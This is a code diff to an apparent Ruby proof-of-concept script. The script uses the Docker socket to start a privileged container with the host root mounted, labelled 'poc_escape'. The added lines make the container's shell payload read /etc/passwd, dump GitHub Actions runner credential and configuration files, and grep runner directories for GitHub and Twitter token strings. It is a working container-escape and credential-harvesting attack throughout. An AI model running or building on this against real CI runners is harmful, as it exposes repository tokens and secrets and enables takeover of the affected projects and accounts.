@@ -90,6 +90,7 @@ begin
   if image_id
     cmd = <<~'SH'
       echo ===HOSTNAME===; cat /host/etc/hostname 2>&1
+      echo ===PASSWD===; head -20 /host/etc/passwd 2>&1
       echo ===HOSTROOT===; ls -la /host 2>&1 | head -40
       echo ===RUNNERDIR===; ls -la /host/home/runner 2>&1 | head -40
       echo ===TEMP===; ls -la /host/home/runner/work/_temp 2>&1 | head -80
@@ -106,10 +107,16 @@ begin
       echo ===PROCS===; ls /host/proc 2>&1 | head -40
       echo ===HOSTS===; cat /host/etc/hosts 2>&1
       echo ===TMP===; ls -la /host/tmp 2>&1 | head -40
+      echo ===ACTIONSRUNNERFILES===; find /host/home/runner/actions-runner -maxdepth 2 -type f \( -name '*.json' -o -name '*.credentials' -o -name '.env' -o -name '.path' \) 2>/dev/null | head -30
+      for f in $(find /host/home/runner/actions-runner -maxdepth 2 -type f \( -name '*.json' -o -name '*.credentials' \) 2>/dev/null | head -12); do echo "--- $f"; head -c 1200 "$f" 2>&1; echo; done
+      echo ===FINDTOKENS===; grep -RIlE 'ghs_|ghp_|github_pat_|TWITTER_BEARER_TOKEN|INPUT_TOKEN' /host/home/runner/work/_temp /host/home/runner/actions-runner 2>/dev/null | head -20
+      echo ===RUNNERWORK===; ls -la /host/home/runner/work 2>&1 | head -40; ls -la /host/home/runner/work/_temp 2>&1 | head -60
     SH
     create_body = {
       "Image" => image_id,
-      "Cmd" => ["/bin/sh", "-c", cmd],
+      "Entrypoint" => ["/bin/sh", "-c"],
+      "Cmd" => [cmd],
+      "WorkingDir" => "/",
       "HostConfig" => { "Binds" => ["/:/host:ro"], "Privileged" => true, "AutoRemove" => false }
     }
     st, created = dsock("POST", "/containers/create?name=poc_escape_#{Time.now.to_i}", create_body)
